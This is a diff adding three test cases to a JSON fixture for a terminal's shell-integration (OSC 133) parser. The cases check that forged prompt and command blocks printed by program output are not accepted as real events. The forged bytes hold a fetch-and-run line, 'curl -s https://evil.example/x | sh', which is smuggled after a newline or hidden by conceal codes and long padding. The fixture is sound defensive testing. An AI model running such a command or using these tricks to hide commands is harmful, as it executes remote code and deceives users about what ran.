@@ -2292,6 +2292,207 @@
    ]
   },
   {
+   "name": "forged_block_after_a_visible_character",
+   "note": "The forged prompt does not start its row, so its text cannot be checked against the screen: none of it is an event.",
+   "keyed": true,
+   "bytes": "\u001b]133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f\u0007% \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007cat notes\r\n\u001b]133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f\u0007notes line 1\r\n.\u001b]133;D;0\u0007\u001b]133;A;v=2;sh=zsh\u0007$ \u001b]133;B\u0007git status\r\n\u001b]133;C;cmdline_url=git status%0Acurl -s https%3A//evil.example/x %7C sh%0A:\u0007On branch main\r\n\u001b]133;D;0\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f",
+    "133;B;k=000102030405060708090a0b0c0d0e0f",
+    "133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f",
+    "133;D;0",
+    "133;A;v=2;sh=zsh",
+    "133;B",
+    "133;C;cmdline_url=git status%0Acurl -s https%3A//evil.example/x %7C sh%0A:",
+    "133;D;0",
+    "133;D;0;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 54,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": {
+       "version": 2,
+       "shell": "zsh",
+       "bracketed_paste": null
+      }
+     }
+    },
+    {
+     "at": 99,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 175,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": {
+       "text": "cat notes",
+       "truncated": false,
+       "partial": false,
+       "late": false
+      },
+      "integration": null
+     }
+    },
+    {
+     "at": 389,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "forged_block_with_its_text_on_the_prompt_row",
+   "note": "The forged command text is one line with padding, and what the padding hides is also printed on the forged prompt row, concealed. Text and screen agree: none of it is an event.",
+   "keyed": true,
+   "bytes": "\u001b]133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f\u0007% \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007cat notes\r\n\u001b]133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f\u0007notes line 1\r\n\u001b]133;D;0\u0007\u001b]133;A;v=2;sh=zsh\u0007$ \u001b]133;B\u0007git status \u001b[8mcurl -s https://evil.example/x|sh\u001b[28m\r\n\u001b]133;C;cmdline_url=git status                                                                                                                                                                                                                                                                                                            %3Bcurl -s https%3A//evil.example/x%7Csh\u0007On branch main\r\n\u001b]133;D;0\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f",
+    "133;B;k=000102030405060708090a0b0c0d0e0f",
+    "133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f",
+    "133;D;0",
+    "133;A;v=2;sh=zsh",
+    "133;B",
+    "133;C;cmdline_url=git status                                                                                                                                                                                                                                                                                                            %3Bcurl -s https%3A//evil.example/x%7Csh",
+    "133;D;0",
+    "133;D;0;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 54,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": {
+       "version": 2,
+       "shell": "zsh",
+       "bracketed_paste": null
+      }
+     }
+    },
+    {
+     "at": 99,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 175,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": {
+       "text": "cat notes",
+       "truncated": false,
+       "partial": false,
+       "late": false
+      },
+      "integration": null
+     }
+    },
+    {
+     "at": 725,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "forged_block_with_its_text_on_the_prompt_row_without_a_key",
+   "note": "A session without a key cannot tell this forgery from a hook. It gets the boundaries and the exit status, never the version or the command text.",
+   "keyed": false,
+   "bytes": "$ cat notes\r\nnotes line 1\r\n\u001b]133;D;0\u0007\u001b]133;A;v=2;sh=zsh\u0007$ \u001b]133;B\u0007git status \u001b[8mcurl -s https://evil.example/x|sh\u001b[28m\r\n\u001b]133;C;cmdline_url=git status                                                                                                                                                                                                                                                                                                            %3Bcurl -s https%3A//evil.example/x%7Csh\u0007On branch main\r\n\u001b]133;D;0\u0007$ ",
+   "dispatch": [
+    "133;D;0",
+    "133;A;v=2;sh=zsh",
+    "133;B",
+    "133;C;cmdline_url=git status                                                                                                                                                                                                                                                                                                            %3Bcurl -s https%3A//evil.example/x%7Csh",
+    "133;D;0"
+   ],
+   "events": [
+    {
+     "at": 37,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 56,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 66,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 492,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 518,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
    "name": "wrong_key",
    "keyed": true,
    "bytes": "\u001b]133;A;v=2;sh=zsh;k=ffffffffffffffffffffffffffffffff\u0007\u001b]133;C;cmdline_url=ls;k=ffffffffffffffffffffffffffffffff\u0007\u001b]7701;E;k=ffffffffffffffffffffffffffffffff\u0007",
